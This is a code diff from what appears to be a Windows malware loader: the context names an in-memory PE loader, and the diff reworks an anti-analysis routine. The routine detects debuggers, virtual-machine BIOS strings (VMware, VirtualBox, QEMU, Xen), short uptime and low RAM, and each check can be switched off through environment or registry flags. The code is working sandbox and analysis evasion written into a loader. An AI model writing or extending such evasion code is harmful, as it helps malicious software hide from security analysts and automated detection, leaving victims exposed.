@@ -705,32 +705,51 @@ void PELoader(char* data, DWORD datasize) {
 }
 
 // ================== ANTI-ANALYSIS & CLEANUP ==================
+// Each check is runtime-configurable: set the same-named environment
+// variable to 1 to skip it for one run (AA_SKIP_DEBUGGER, AA_SKIP_BIOS,
+// AA_SKIP_UPTIME, AA_SKIP_RAM). LZ_ALLOW_VM=1 still skips everything.
+static const char* AA_BIOS_TOKENS[] = { "VMWARE", "VBOX", "QEMU", "XEN", "INNOTEK", NULL };
+
+static int aa_flag(const char* name) {
+    char buf[8] = {0};
+    DWORD n = sizeof(buf);
+    if (RegGetValueA(HKEY_CURRENT_USER, "Environment", name, RRF_RT_REG_SZ, NULL, buf, &n) == ERROR_SUCCESS
+        || GetEnvironmentVariableA(name, buf, sizeof(buf)) > 0) {
+        return buf[0] == '1';
+    }
+    return 0;
+}
+
 BOOL anti_analysis() {
-    if (IsDebuggerPresent()) return TRUE;
-    // Escape hatch for lab VMs: set LZ_ALLOW_VM=1 to skip the BIOS
-    // vendor check only (debugger, uptime and RAM checks stay active).
+    if (!aa_flag("AA_SKIP_DEBUGGER") && IsDebuggerPresent()) return TRUE;
     char allowBuf[8] = {0};
     DWORD allowSize = sizeof(allowBuf);
     if (RegGetValueA(HKEY_CURRENT_USER, "Environment", "LZ_ALLOW_VM", RRF_RT_REG_SZ, NULL, allowBuf, &allowSize) == ERROR_SUCCESS
         || GetEnvironmentVariableA("LZ_ALLOW_VM", allowBuf, sizeof(allowBuf)) > 0) {
         if (allowBuf[0] == '1') return FALSE;
     }
-    HKEY hKey;
-    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System", 0, KEY_READ, &hKey) == ERROR_SUCCESS) {
-        char buffer[256];
-        DWORD size = sizeof(buffer);
-        if (RegQueryValueExA(hKey, "SystemBiosVersion", NULL, NULL, (LPBYTE)buffer, &size) == ERROR_SUCCESS) {
-            if (strstr(buffer, "VMWARE") || strstr(buffer, "VBOX") || strstr(buffer, "QEMU") || strstr(buffer, "XEN")) {
-                RegCloseKey(hKey);
-                return TRUE;
+    if (!aa_flag("AA_SKIP_BIOS")) {
+        HKEY hKey;
+        if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System", 0, KEY_READ, &hKey) == ERROR_SUCCESS) {
+            char buffer[256];
+            DWORD size = sizeof(buffer);
+            if (RegQueryValueExA(hKey, "SystemBiosVersion", NULL, NULL, (LPBYTE)buffer, &size) == ERROR_SUCCESS) {
+                for (int i = 0; AA_BIOS_TOKENS[i]; i++) {
+                    if (strstr(buffer, AA_BIOS_TOKENS[i])) {
+                        RegCloseKey(hKey);
+                        return TRUE;
+                    }
+                }
             }
+            RegCloseKey(hKey);
         }
-        RegCloseKey(hKey);
     }
-    if (GetTickCount() < 60000) return TRUE;
-    MEMORYSTATUSEX mem = {0}; mem.dwLength = sizeof(mem);
-    GlobalMemoryStatusEx(&mem);
-    if (mem.ullTotalPhys < 2ULL * 1024 * 1024 * 1024) return TRUE;
+    if (!aa_flag("AA_SKIP_UPTIME") && GetTickCount() < 60000) return TRUE;
+    if (!aa_flag("AA_SKIP_RAM")) {
+        MEMORYSTATUSEX mem = {0}; mem.dwLength = sizeof(mem);
+        GlobalMemoryStatusEx(&mem);
+        if (mem.ullTotalPhys < 2ULL * 1024 * 1024 * 1024) return TRUE;
+    }
     return FALSE;
 }
 
